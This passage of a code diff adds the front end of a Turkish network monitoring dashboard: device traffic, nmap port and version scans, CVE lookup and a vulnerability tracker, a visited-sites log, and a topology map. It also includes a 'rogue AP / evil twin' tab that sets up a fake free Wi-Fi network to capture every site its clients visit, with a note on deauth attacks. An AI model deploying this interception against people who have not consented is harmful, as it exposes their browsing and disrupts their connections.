+          <div class="kpi-val c-cyan" id="fcUp">0.0 Kbps</div>
+          <div class="kpi-sub" id="fcUpPeak">Zirve: 0.0 Kbps</div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-lbl"><span>Cihaz Toplam Verisi</span><span>IO</span></div>
+          <div class="kpi-val" id="fcTot">0 B</div>
+          <div class="kpi-sub" id="fcTotSub">↓ 0 B · ↑ 0 B</div>
+        </div>
+        <div class="kpi">
+          <div class="kpi-lbl"><span>Son Girilen Site</span><span class="c-indigo">SITE</span></div>
+          <div class="kpi-val c-indigo" style="font-size:18px" id="fcApp">-</div>
+          <div class="kpi-sub" id="fcPing">Ping: -</div>
+        </div>
+      </div>
+
+      <div class="grid-focus">
+        <div class="panel">
+          <div class="panel-head">
+            <div>
+              <h2 class="panel-title">Cihazın Gerçek Zamanlı Trafik Grafiği (Kbps)</h2>
+              <div class="panel-hint"><span class="c-green">● İndirme</span> &nbsp; <span class="c-cyan">● Yükleme</span> (Son 90 Saniye)</div>
+            </div>
+          </div>
+          <canvas id="focusChart"></canvas>
+
+          <div style="margin-top:18px;border-top:1px solid var(--border);padding-top:14px">
+            <div class="panel-title" style="font-size:13px;margin-bottom:8px">🚫 Bu Cihaz İçin Site Engelleme (DNS Sinkhole)</div>
+            <div class="toolbar" style="margin-bottom:8px">
+              <input class="search-input" id="blockDomainInput" placeholder="Engellenecek site (örn: facebook.com, youtube.com)">
+              <button class="btn btn-block" onclick="addBlockedDomain()">Siteyi Engelle</button>
+            </div>
+            <div id="blockedDomainsList" style="display:flex;gap:6px;flex-wrap:wrap"></div>
+          </div>
+        </div>
+
+        <div class="panel">
+          <div class="panel-head">
+            <div>
+              <h2 class="panel-title">👣 Anlık Adım & Aktivite Zaman Tüneli</h2>
+              <div class="panel-hint">Cihazın saniye saniye attığı ağ adımları</div>
+            </div>
+          </div>
+          <div class="feed" id="fcTimeline" style="max-height:390px"></div>
+        </div>
+      </div>
+
+      <!-- DERİN PORT & SERVİS TARAMA SONUÇLARI -->
+      <div class="panel" style="margin-bottom:20px">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title"><svg class="ico ico-sm" viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg> Derin Port, Sürüm ve Banner Analizi (Active Probe)</h2>
+            <div class="panel-hint">Hedef IP üzerindeki açık portları ve çalışan servislerin yanıt başlıklarını (Banner) analiz eder</div>
+          </div>
+          <button class="btn btn-watch" id="btnDeepScan" onclick="runDeepScan()"><svg class="ico ico-sm" viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg> Derin Port & Sürüm Tara</button>
+        </div>
+        <div id="deepScanResult" style="font-size:12.5px;color:var(--muted)">Tarama başlatmak için sağdaki butona tıklayın.</div>
+        <div id="cveSearchBox" style="display:none;margin-top:14px;border-top:1px solid var(--border);padding-top:14px"></div>
+      </div>
+
+      <!-- ZAFİYET & YAMA TAKİP KAYITLARI -->
+      <div class="panel" style="margin-bottom:20px">
+        <div class="panel-head">
+          <div>
+            <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><path d="M12 22s8-4 8-10V5l-8-3-8 3v7c0 6 8 10 8 10z"/></svg> Cihaz Zafiyet & Yama Takibi</h2>
+            <div class="panel-hint">Derin taramada bulduğunuz CVE kodlarını, risk seviyelerini ve yama durumlarını kalıcı olarak takip edin (logs/vulnerabilities.json)</div>
+          </div>
+          <div class="btn-group">
+            <button class="btn btn-amber" onclick="promptAddVuln('', '', '')">+ Manuel CVE / Not Ekle</button>
+            <a class="btn btn-ghost" href="/api/export_vulns.csv">CSV Raporu</a>
+          </div>
+        </div>
+        <div class="feed" id="fcVulns" style="max-height:260px"></div>
+      </div>
+
+      <div class="grid-2">
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Ziyaret Edilen Siteler (Sadeleştirilmiş)</h2>
+            <input class="search-input" id="fcSiteFilter" style="max-width:220px;padding:6px 10px;font-size:12px" placeholder="Site ara...">
+          </div>
+          <div class="feed" id="fcSites" style="max-height:280px"></div>
+        </div>
+        <div class="panel">
+          <div class="panel-head">
+            <h2 class="panel-title">Bağlanılan Harici Sunucu IP'leri</h2>
+            <span class="panel-hint">Uzak uç noktalar ve portlar</span>
+          </div>
+          <div class="feed" id="fcRemotes" style="max-height:280px"></div>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- TAB 4: SAHTE WI-FI (ROGUE AP / EVIL TWIN LAB) -->
+  <section class="section" id="tab-rogue">
+    <div class="ap-banner">
+      <div style="display:flex;justify-content:space-between;align-items:center;flex-wrap:wrap;gap:14px">
+        <div>
+          <div class="brand-sub" style="color:var(--amber)">ROGUE ACCESS POINT / EVIL TWIN LABORATUVARI</div>
+          <h2 style="margin:4px 0;font-size:20px">Sahte Wi-Fi Erişim Noktası Yönetimi</h2>
+          <div style="font-size:12px;color:var(--muted)">Bilgisayarınızı bir erişim noktasına (Hotspot) dönüştürür. Bu ağa bağlanan cihazların tüm trafiği ARP Spoofing gerekmeden doğrudan bu panele akar.</div>
+        </div>
+        <div id="apStatusBadge" class="tag tag-off">YAYIN KAPALI</div>
+      </div>
+    </div>
+
+    <div class="grid-2">
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M1.42 9a16 16 0 0 1 21.16 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><circle cx="12" cy="20" r="1"/></svg> Erişim Noktası Yapılandırması</h2>
+        </div>
+        <div style="display:flex;flex-direction:column;gap:12px">
+          <div>
+            <div style="font-size:12px;color:var(--muted);margin-bottom:5px">Sahte Wi-Fi Adı (SSID)</div>
+            <input class="search-input" style="width:100%" id="apSsidInput" value="Ucretsiz_WiFi_5G" placeholder="Örn: Kafe_Ucretsiz_WiFi">
+          </div>
+          <div>
+            <div style="font-size:12px;color:var(--muted);margin-bottom:5px">Wi-Fi Şifresi (En az 8 karakter)</div>
+            <input class="search-input" style="width:100%" id="apPassInput" value="12345678" placeholder="En az 8 karakter">
+          </div>
+          <div class="btn-group" style="margin-top:6px">
+            <button class="btn btn-norm" id="btnStartAp" onclick="controlFakeWifi('start')"><svg class="ico ico-sm" viewBox="0 0 24 24"><polygon points="5 3 19 12 5 21 5 3"/></svg> Yayını Başlat</button>
+            <button class="btn btn-block" id="btnStopAp" onclick="controlFakeWifi('stop')"><svg class="ico ico-sm" viewBox="0 0 24 24"><rect x="5" y="5" width="14" height="14" rx="2"/></svg> Yayını Durdur</button>
+          </div>
+          <div id="apMsg" style="font-size:12px;color:var(--cyan)"></div>
+        </div>
+      </div>
+
+      <div class="panel">
+        <div class="panel-head">
+          <h2 class="panel-title">ℹ️ Teknik Çalışma Mantığı & Donanım Notu</h2>
+        </div>
+        <div style="font-size:12.5px;color:var(--muted);line-height:1.7">
+          <p><b>1. Doğrudan Trafik Yakalama:</b> Kişi bu sahte Wi-Fi ağına bağlandığında bilgisayarınız sanal bir yönlendirici (<span class="mono c-cyan">192.168.137.1</span>) görevi görür. Cihazlar tablosunda <span class="tag tag-rogue">Sahte Wi-Fi İstemcisi</span> etiketiyle görünür ve girdiği tüm siteler otomatik yakalanır.</p>
+          <p><b>2. Router Dışında Ağdan Atma (802.11 Deauth):</b> Başka bir modeme bağlı cihazı kendi modeminize bağlı olmadan havadan koparmak için Wi-Fi kartınızın <b>Monitor Mode & Packet Injection</b> desteklemesi (harici USB adaptör) gerekir.</p>
+        </div>
+      </div>
+    </div>
+  </section>
+
+  <!-- TAB 5: ZİYARET EDİLEN SİTELER -->
+  <section class="section" id="tab-dns">
+    <div class="panel">
+      <div class="panel-head">
+        <div>
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="2" y1="12" x2="22" y2="12"/><path d="M12 2a15.3 15.3 0 0 1 4 10 15.3 15.3 0 0 1-4 10 15.3 15.3 0 0 1-4-10 15.3 15.3 0 0 1 4-10z"/></svg> Ziyaret Edilen Web Siteleri (Cihaz Eşleştirmeli)</h2>
+          <div class="panel-hint">Alt alan adları ve CDN sunucuları otomatik olarak ana siteye (örn. <b>facebook.com</b>, <b>youtube.com</b>) dönüştürülür.</div>
+        </div>
+        <div class="btn-group">
+          <button class="btn btn-ghost" id="pauseDnsBtn" onclick="toggleDnsPause()"><svg class="ico ico-sm" viewBox="0 0 24 24"><rect x="6" y="4" width="4" height="16"/><rect x="14" y="4" width="4" height="16"/></svg> Akışı Duraklat</button>
+          <a class="btn btn-norm" href="/api/export_dns.csv"><svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M21 15v4a2 2 0 0 1-2 2H5a2 2 0 0 1-2-2v-4"/><polyline points="7 10 12 15 17 10"/><line x1="12" y1="15" x2="12" y2="3"/></svg> CSV İndir</a>
+        </div>
+      </div>
+      <div class="toolbar">
+        <input class="search-input" id="dnsSearch" placeholder="Cihaz adı, IP adresi veya site adı ara (örn: facebook, youtube, iPhone)...">
+        <label class="toggle-lbl">
+          <input type="checkbox" id="showNoiseToggle" onchange="renderFeeds()">
+          Arka plan telemetri/sistem isteklerini de göster
+        </label>
+      </div>
+      <div class="feed" id="fullDnsFeed" style="max-height:580px"></div>
+    </div>
+  </section>
+
+  <!-- TAB 6: CANLI AĞ TOPOLOJİSİ HARİTASI -->
+  <section class="section" id="tab-topology">
+    <div class="panel">
+      <div class="panel-head">
+        <div>
+          <h2 class="panel-title"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="2.5"/><circle cx="5" cy="6" r="2"/><circle cx="19" cy="6" r="2"/><circle cx="5" cy="18" r="2"/><circle cx="19" cy="18" r="2"/><line x1="6.7" y1="7.2" x2="10.1" y2="10.3"/><line x1="17.3" y1="7.2" x2="13.9" y2="10.3"/><line x1="6.7" y1="16.8" x2="10.1" y2="13.7"/><line x1="17.3" y1="16.8" x2="13.9" y2="13.7"/></svg> Canlı Yerel Ağ Topolojisi ve Müdahale Haritası</h2>
+          <div class="panel-hint">Canlı Sinir Ağı · Yakınlaştırdıkça detaylar açılır (Semantic Zoom) · Kategoriye tıkla: odaklan · Cihaza tıkla: yönet</div>
+        </div>
+        <div class="btn-group">
+          <button class="filter-btn active" id="topoModeCluster" onclick="setTopoLayout('cluster')"><svg class="ico" viewBox="0 0 24 24"><circle cx="12" cy="12" r="2.5"/><circle cx="5" cy="6" r="2"/><circle cx="19" cy="6" r="2"/><circle cx="5" cy="18" r="2"/><circle cx="19" cy="18" r="2"/><line x1="6.7" y1="7.2" x2="10.1" y2="10.3"/><line x1="17.3" y1="7.2" x2="13.9" y2="10.3"/><line x1="6.7" y1="16.8" x2="10.1" y2="13.7"/><line x1="17.3" y1="16.8" x2="13.9" y2="13.7"/></svg> Canlı Sinir Ağı</button>
+          <button class="filter-btn" id="topoModeTree" onclick="setTopoLayout('tree')"><svg class="ico ico-sm" viewBox="0 0 24 24"><circle cx="5" cy="12" r="2"/><circle cx="19" cy="6" r="2"/><circle cx="19" cy="18" r="2"/><path d="M7 12h5v-6h5M12 12v6h5"/></svg> Hiyerarşi</button>
+          <button class="filter-btn" id="topoModeMatrix" onclick="setTopoLayout('matrix')"><svg class="ico ico-sm" viewBox="0 0 24 24"><rect x="3" y="3" width="7" height="7" rx="1"/><rect x="14" y="3" width="7" height="7" rx="1"/><rect x="14" y="14" width="7" height="7" rx="1"/><rect x="3" y="14" width="7" height="7" rx="1"/></svg> 500+ Matris</button>
+        </div>
+      </div>
+
+      <div class="topo-controls">
+        <input class="search-input" id="topoSearch" placeholder="Haritada IP, isim, MAC veya tür ara...">
+        <label class="toggle-lbl">
+          <input type="checkbox" id="topoOnlyActive" checked onchange="onTopoFilterChange()">
+          Sadece Aktifler
+        </label>
+        <label class="toggle-lbl" id="topoLabelToggleWrap">
+          <input type="checkbox" id="topoShowLabels" onchange="drawTopology()">
+          Etiketleri Artır
+        </label>
+        <button class="filter-btn" id="topoSimBtn" onclick="toggleTopoSim500()" title="Gerçek ağa dokunmadan 500 cihazlık ölçek testini önizler"><svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M9 3h6M10 3v6.5L4.5 19a2 2 0 0 0 1.7 3h11.6a2 2 0 0 0 1.7-3L14 9.5V3"/></svg> 500 Cihaz Önizleme</button>
+        <span class="dev-count-hint" id="topoStatsHint"></span>
+      </div>
+
+      <div class="sim-banner" id="topoSimBanner">
+        <span><b>🧪 Önizleme Modu Aktif:</b> Şu an 500 sanal cihazla ölçek testi görüntülüyorsunuz. Gerçek ağ verileriniz etkilenmez.</span>
+        <button class="btn btn-amber" style="padding:4px 9px;font-size:11px" onclick="toggleTopoSim500()">Gerçek Ağa Dön</button>
+      </div>
+
+      <div class="topo-breadcrumb" id="topoBreadcrumb"></div>
+
+      <div class="topo-shell">
+        <div class="topo-stage" id="topoStage">
+          <div class="topo-legend">
+            <span><b class="c-cyan">●</b> Modem / Bu PC</span>
+            <span><b class="c-green">●</b> Aktif</span>
+            <span><b class="c-indigo">●</b> İzlemede</span>
+            <span><b class="c-amber">●</b> Kısıtlı / Sahte Wi-Fi</span>
+            <span><b class="c-red">●</b> Ağdan Atıldı</span>
+            <span><b class="c-dim">●</b> Pasif</span>
+          </div>
+          <canvas id="topologyCanvas"></canvas>
+          <div class="topo-matrix" id="topoMatrix"></div>
+          <div class="topo-tooltip" id="topoTooltip"></div>
+          <div class="topo-zoom-bar" id="topoZoomBar">
+            <button title="Yakınlaştır" onclick="zoomTopo(1.22)">+</button>
+            <button title="Uzaklaştır" onclick="zoomTopo(0.82)">−</button>
+            <button title="Ekrana Sığdır" style="width:auto;padding:0 9px;font-size:11px" onclick="resetTopoView()">Sığdır</button>
+          </div>
+        </div>
+
+        <aside class="topo-inspector" id="topoInspector">
+          <div class="empty-state" style="padding:44px 12px">
+            <div class="es-icon">🧭</div>
+            Detaylarını görmek ve doğrudan müdahale etmek için haritadan bir cihaza tıklayın.
+          </div>
+        </aside>
+      </div>
+    </div>
+  </section>
+
+  <!-- TAB 7: OLAY GÜNLÜĞÜ -->
+  <section class="section" id="tab-events">
+    <div class="panel">
+      <div class="panel-head">
+        <div>
+          <h2 class="panel-title">Sistem ve Güvenlik Olay Günlüğü</h2>
+          <div class="panel-hint">Yeni cihaz katılımları, bağlantı kopmaları ve laboratuvar test işlemleri</div>
+        </div>
+      </div>
+      <div class="feed" id="fullEventFeed" style="max-height:560px"></div>
+    </div>
+  </section>
+</main>
+<div class="toast-stack" id="toastStack"></div>
+
+<script>
+const $ = id => document.getElementById(id);
+
+const UI_ICONS = {
+  eye: '<svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M1 12s4-8 11-8 11 8 11 8-4 8-11 8-11-8-11-8z"/><circle cx="12" cy="12" r="3"/></svg>',
+  gauge: '<svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M12 14l4-4"/><path d="M3.34 19a10 10 0 1 1 17.32 0"/></svg>',
+  ban: '<svg class="ico ico-sm" viewBox="0 0 24 24"><circle cx="12" cy="12" r="10"/><line x1="4.93" y1="4.93" x2="19.07" y2="19.07"/></svg>',
+  check: '<svg class="ico ico-sm" viewBox="0 0 24 24"><polyline points="20 6 9 17 4 12"/></svg>',
+  search: '<svg class="ico ico-sm" viewBox="0 0 24 24"><circle cx="11" cy="11" r="8"/><line x1="21" y1="21" x2="16.65" y2="16.65"/></svg>',
+  edit: '<svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M11 4H4a2 2 0 0 0-2 2v14a2 2 0 0 0 2 2h14a2 2 0 0 0 2-2v-7"/><path d="M18.5 2.5a2.121 2.121 0 0 1 3 3L12 15l-4 1 1-4 9.5-9.5z"/></svg>',
+  tag: '<svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M20.59 13.41l-7.17 7.17a2 2 0 0 1-2.83 0L2 12V2h10l8.59 8.59a2 2 0 0 1 0 2.82z"/><line x1="7" y1="7" x2="7.01" y2="7"/></svg>',
+  zap: '<svg class="ico ico-sm" viewBox="0 0 24 24"><polygon points="13 2 3 14 12 14 11 22 21 10 12 10 13 2"/></svg>',
+  target: '<svg class="ico ico-sm" viewBox="0 0 24 24"><circle cx="12" cy="12" r="8"/><circle cx="12" cy="12" r="3"/></svg>',
+  stop: '<svg class="ico ico-sm" viewBox="0 0 24 24"><rect x="5" y="5" width="14" height="14" rx="2"/></svg>',
+  play: '<svg class="ico ico-sm" viewBox="0 0 24 24"><polygon points="5 3 19 12 5 21 5 3"/></svg>',
+  pause: '<svg class="ico ico-sm" viewBox="0 0 24 24"><rect x="6" y="4" width="4" height="16"/><rect x="14" y="4" width="4" height="16"/></svg>',
+  wifi: '<svg class="ico ico-sm" viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0"/><path d="M8.53 16.11a6 6 0 0 1 6.95 0"/><circle cx="12" cy="20" r="1"/></svg>'
+};
+
+function showToast(msg, type = "info") {
+  const stack = $("toastStack");
+  if (!stack) return;
+  const el = document.createElement("div");
+  el.className = "toast " + type;
+  const icon = type === "ok" ? UI_ICONS.check : type === "err" ? UI_ICONS.ban : UI_ICONS.target;
+  el.innerHTML = `<span class="${type === 'ok' ? 'c-green' : type === 'err' ? 'c-red' : 'c-cyan'}">${icon}</span><span>${escHtml(msg)}</span>`;
+  stack.appendChild(el);
+  setTimeout(() => {
+    el.style.opacity = "0";
+    el.style.transform = "translateY(8px)";
+    el.style.transition = "all .2s ease";
+    setTimeout(() => el.remove(), 220);
+  }, 3200);
+}
+
+const fmtB = n => { const u=["B","KB","MB","GB","TB"]; let i=0; while(n>=1024&&i<4){n/=1024;i++} return n.toFixed(i?1:0)+" "+u[i]; };
+const msCls = v => v==null?"c-red":v<50?"c-green":v<150?"c-amber":"c-red";
+
+let appData = null;
+let currentFilter = "all";
+let focusIp = null;
+let dnsPaused = false;
+let failCount = 0;
+
+function switchTab(tab) {
+  document.querySelectorAll(".nav-item").forEach(n => n.classList.toggle("active", n.dataset.tab === tab));
+  document.querySelectorAll(".section").forEach(s => s.classList.remove("active"));
+  $("tab-" + tab).classList.add("active");
+  const isTopo = tab === "topology";
+  document.body.classList.toggle("topo-focus-mode", isTopo);
+  window.scrollTo({top: 0, behavior: "instant"});
+  if (isTopo && appData) {
+    topoState.autoFitted = false;
+    requestAnimationFrame(() => drawTopology());
+  }
+}
+
+document.querySelectorAll(".nav-item").forEach(el => {
+  el.onclick = () => switchTab(el.dataset.tab);
+});
+
+document.querySelectorAll("#tab-devices .filter-btn[data-filter]").forEach(btn => {
+  btn.onclick = () => {
+    document.querySelectorAll("#tab-devices .filter-btn[data-filter]").forEach(b => b.classList.remove("active"));
+    btn.classList.add("active");
+    currentFilter = btn.dataset.filter;
+    if (appData) renderDevices();
+  };
+});
+
+$("focusSelect").onchange = (e) => {
+  focusIp = e.target.value || null;
+  $("deepScanResult").textContent = "Tarama başlatmak için sağdaki butona tıklayın.";
+  if ($("cveSearchBox")) { $("cveSearchBox").style.display = "none"; $("cveSearchBox").innerHTML = ""; }
+  renderFocusPanel();
+};
+
+function toggleDnsPause() {
+  dnsPaused = !dnsPaused;
+  $("pauseDnsBtn").innerHTML = dnsPaused ? `${UI_ICONS.play} Akışı Devam Ettir` : `${UI_ICONS.pause} Akışı Duraklat`;
+}
+
+async function triggerScan() {
+  try {
+    await fetch("/api/scan_now", {method: "POST"});
+    update();
+  } catch (e) {}
+}
+
+async function controlFakeWifi(action) {
+  const ssid = $("apSsidInput").value.trim();
+  const password = $("apPassInput").value.trim();
+  $("apMsg").textContent = "İşlem uygulanıyor, lütfen bekleyin...";
+  try {
+    const r = await fetch("/api/fake_wifi", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({action, ssid, password})
+    });
+    const res = await r.json();
+    $("apMsg").textContent = res.msg;
+    $("apMsg").style.color = res.ok ? "var(--green)" : "var(--red)";
+    update();
+  } catch (e) {
+    $("apMsg").textContent = "İstek hatası: " + e.message;
+  }
+}
+
+async function runDeepScan() {
+  if (!focusIp) return;
+  const btn = $("btnDeepScan");
+  const box = $("deepScanResult");
+  btn.disabled = true;
+  btn.textContent = "⏳ Taranıyor (Nmap -sV)...";
+  box.textContent = `${focusIp} için port, durum, servis ve versiyon taraması (nmap -sV) yapılıyor...`;
+  try {
+    const r = await fetch("/api/deep_scan", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({ip: focusIp})
+    });
+    const res = await r.json();
+    if (res.ok && res.data) {
+      const d = res.data;
+      const ni = d.network_info || {};
+      const metaBar = `
+        <div style="display:flex;flex-wrap:wrap;gap:10px;align-items:center;padding:10px 12px;margin-bottom:12px;background:#080c17;border:1px solid var(--border);border-radius:10px;font-size:11.5px">
+          <span><b style="color:var(--muted)">Ağ / SSID:</b> <span class="c-cyan">${escHtml(ni.ssid || "-")}</span> <span class="mono" style="color:var(--dim)">(${escHtml(ni.subnet || "-")})</span></span>
+          <span style="color:var(--border-hi)">|</span>
+          <span><b style="color:var(--muted)">Wi-Fi Adaptörü:</b> <span class="mono" style="color:var(--text)">${escHtml(ni.adapter || ni.iface || "-")}</span></span>
+          <span style="color:var(--border-hi)">|</span>
+          <span><b style="color:var(--muted)">Motor:</b> <span class="port-badge" style="margin:0">${escHtml(d.engine || "Active Probe")}</span></span>
+          <span style="margin-left:auto;color:var(--dim)" class="mono">${d.ping_ms != null ? d.ping_ms + " ms" : "Ping kapalı"}</span>
+        </div>`;
+
+      if (!d.ports.length) {
+        box.innerHTML = metaBar + `<div style="padding:8px 4px"><span class="c-green">✓ Tarama tamamlandı:</span> Açık port tespit edilmedi (Güvenlik duvarı aktif olabilir).</div>`;
+      } else {
+        const rowsHtml = d.ports.map(p => {
+          const portStr = p.port_str || (p.port + "/tcp");
+          const stateStr = p.state || "open";
+          const hasVer = p.version && p.version !== "Sürüm tespit edilemedi";
+          const rawQuery = hasVer ? p.version.replace(/\(.*?\)|\[.*?\]/g, "").trim() : p.service;
+          const safeQ = rawQuery.replace(/'/g, "\'");
+          const safeSvc = (p.service || "").replace(/'/g, "\'");
+          const safeVer = (p.version || "").replace(/'/g, "\'");
+          return `
+            <tr>
+              <td class="mono"><span class="port-badge">${escHtml(portStr)}</span></td>
+              <td><span class="tag tag-on">${escHtml(stateStr)}</span></td>
+              <td class="mono" style="font-weight:600;color:var(--text)">${escHtml(p.service)}</td>
+              <td>
+                <span class="site-root" style="${!hasVer ? 'color:var(--muted);background:rgba(148,163,184,0.08);border-color:rgba(148,163,184,0.18)' : ''}">${escHtml(p.version || "Sürüm tespit edilemedi")}</span>
+                ${p.banner && p.banner !== p.version ? `<div class="site-raw" style="margin-top:3px">${escHtml(p.banner)}</div>` : ""}
+              </td>
+              <td style="text-align:right;white-space:nowrap">
+                <div class="btn-group" style="justify-content:flex-end">
+                  <button class="btn btn-watch" style="padding:4px 8px;font-size:11px" onclick="searchCvesInPanel('${escHtml(safeQ)}','${escHtml(portStr)}','${escHtml(safeSvc)}','${escHtml(safeVer)}')" title="NVD veritabanında ara ve sonuçları panelde göster">${UI_ICONS.search} CVE Ara</button>
+                  <button class="btn btn-amber" style="padding:4px 8px;font-size:11px" onclick="promptAddVuln('${escHtml(portStr)}','${escHtml(safeSvc)}','${escHtml(safeVer)}')">+ Kaydet</button>
+                </div>
+              </td>
+            </tr>`;
+        }).join("");
+
+        box.innerHTML = metaBar + `
+          <div class="table-wrap">
+            <table style="min-width:680px">
+              <thead>
+                <tr>
+                  <th style="width:110px">PORT</th>
+                  <th style="width:100px">STATE</th>
+                  <th style="width:160px">SERVICE</th>
+                  <th>VERSION</th>
+                  <th style="width:205px;text-align:right">ANALİZ & TAKİP</th>
+                </tr>
+              </thead>
+              <tbody>${rowsHtml}</tbody>
+            </table>
+          </div>`;
+      }
+    }
+  } catch (e) {
+    box.textContent = "Tarama hatası: " + e.message;
+  } finally {
+    btn.disabled = false;
+    btn.innerHTML = `${UI_ICONS.search} Derin Port & Sürüm Tara`;
+  }
+}
+
+
+
+let _lastCveItems = [];
+let _lastCveCtx = {portStr: "", service: "", version: ""};
+
+async function searchCvesInPanel(query, portStr, service, version) {
+  const box = $("cveSearchBox");
+  if (!box) return;
+  _lastCveCtx = {portStr: portStr || "", service: service || "", version: version || ""};
+  box.style.display = "block";
+  box.innerHTML = `<div style="font-size:12.5px;color:var(--cyan)">⏳ <b>${escHtml(query)}</b> için NIST NVD veritabanında CVE araması yapılıyor...</div>`;
+  box.scrollIntoView({behavior: "smooth", block: "nearest"});
+
+  try {
+    const r = await fetch("/api/cve_search", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({query})
+    });
+    const res = await r.json();
+    const nvdUrl = "https://nvd.nist.gov/vuln/search/results?form_type=Basic&results_type=overview&query=" + encodeURIComponent(query) + "&search_type=all";
+
+    if (!res.ok) {
+      box.innerHTML = `<div style="display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap">
+        <span class="c-red" style="font-size:12px">⚠ ${escHtml(res.msg || "Arama başarısız")}</span>
+        <a class="btn btn-ghost" style="padding:4px 9px;font-size:11px" href="${nvdUrl}" target="_blank" rel="noopener noreferrer">NVD'de Aç ↗</a>
+      </div>`;
+      return;
+    }
+
+    _lastCveItems = res.items || [];
+    const header = `
+      <div style="display:flex;justify-content:space-between;align-items:center;gap:10px;flex-wrap:wrap;margin-bottom:10px">
+        <div style="font-size:12.5px">
+          <b>🔎 NVD CVE Sonuçları:</b> <span class="c-cyan">${escHtml(query)}</span>
+          <span style="color:var(--muted);margin-left:6px">(Toplam ${res.total} kayıt, ilk ${_lastCveItems.length} gösteriliyor)</span>
+        </div>
+        <div class="btn-group">
+          <a class="btn btn-ghost" style="padding:4px 9px;font-size:11px" href="${nvdUrl}" target="_blank" rel="noopener noreferrer">Tümünü NVD'de Aç ↗</a>
+          <button class="btn btn-ghost" style="padding:4px 8px;font-size:11px" onclick="$('cveSearchBox').style.display='none'">Kapat ✕</button>
+        </div>
+      </div>`;
+
+    if (!_lastCveItems.length) {
+      box.innerHTML = header + `<div style="color:var(--muted);font-size:12px;padding:8px 4px">Bu sorgu için NVD veritabanında eşleşen CVE kaydı bulunamadı.</div>`;
+      return;
+    }
+
+    const cards = _lastCveItems.map((it, idx) => {
+      const sevCls = it.severity === "Kritik" ? "tag-blk" : it.severity === "Yüksek" ? "tag-rogue" : "tag-watch";
+      const scoreTxt = it.score != null ? `CVSS ${it.score}` : "CVSS -";
+      return `
+        <div class="site-card" style="align-items:flex-start;margin-bottom:6px">
+          <div style="flex:1;min-width:0">
+            <div class="site-left" style="margin-bottom:4px">
+              <span class="tag ${sevCls}">${escHtml(it.severity)} · ${escHtml(scoreTxt)}</span>
+              <a class="port-badge" style="text-decoration:none" href="${escHtml(it.url)}" target="_blank" rel="noopener noreferrer">${escHtml(it.id)} ↗</a>
+              <span class="feed-time">${escHtml(it.published || "")}</span>
+            </div>
+            <div style="font-size:12px;color:var(--muted);line-height:1.45">${escHtml(it.description)}</div>
+          </div>
+          <button class="btn btn-amber" style="padding:5px 9px;font-size:11px;flex-shrink:0" onclick="quickSaveVuln(${idx})">+ Cihaza Kaydet</button>
+        </div>`;
+    }).join("");
+
+    box.innerHTML = header + `<div class="feed" style="max-height:320px">${cards}</div>`;
+  } catch (e) {
+    box.innerHTML = `<div class="c-red" style="font-size:12px">Bağlantı hatası: ${escHtml(e.message)}</div>`;
+  }
+}
+
+async function quickSaveVuln(idx) {
+  if (!focusIp || !appData) return;
+  const it = _lastCveItems[idx];
+  if (!it) return;
+  const d = appData.devices.find(x => x.ip === focusIp);
+  const mac = d ? d.mac : "";
+  try {
+    const r = await fetch("/api/vulns", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({
+        action: "add",
+        ip: focusIp,
+        mac,
+        port: _lastCveCtx.portStr,
+        service: _lastCveCtx.service,
+        version: _lastCveCtx.version,
+        cve: it.id,
+        severity: it.severity,
+        note: it.description
+      })
+    });
+    const res = await r.json();
+    showToast(`${it.id} cihaza kaydedildi`, res.ok ? "ok" : "err");
+    update();
+  } catch (e) {
+    showToast("Kayıt hatası: " + e.message, "err");
+  }
+}
+
+async function promptAddVuln(portStr, service, version) {
+  if (!focusIp || !appData) return;
+  const d = appData.devices.find(x => x.ip === focusIp);
+  const mac = d ? d.mac : "";
+  const cve = prompt("Bulduğunuz CVE kodu veya başlık (örn: CVE-2024-1234):", "");
+  if (cve === null || !cve.trim()) return;
+  const sevPick = prompt("Risk Seviyesi seçin:\n1. Kritik\n2. Yüksek\n3. Orta\n4. Düşük", "2");
+  if (sevPick === null) return;
+  const sevMap = {"1": "Kritik", "2": "Yüksek", "3": "Orta", "4": "Düşük"};
+  const severity = sevMap[sevPick.trim()] || sevPick.trim() || "Orta";
+  const note = prompt("Çözüm / Yama notu (örn: Yazılımı güncelle veya 445 portunu kapat):", "") || "";
+  try {
+    const r = await fetch("/api/vulns", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({action: "add", ip: focusIp, mac, port: portStr, service, version, cve: cve.trim(), severity, note})
+    });
+    const res = await r.json();
+    showToast(res.msg, res.ok ? "ok" : "err");
+    update();
+  } catch (e) {
+    showToast("Kayıt hatası: " + e.message, "err");
+  }
+}
+
+async function setVulnStatus(id, status) {
+  try {
+    const r = await fetch("/api/vulns", {
+      method: "POST",
+      headers: {"Content-Type": "application/json"},
+      body: JSON.stringify({action: "status", id, status})
+    });
+    const res = await r.json();
+    showToast(res.msg, res.ok ? "ok" : "err");
+    update();
+  } catch (e) {}
+}
+
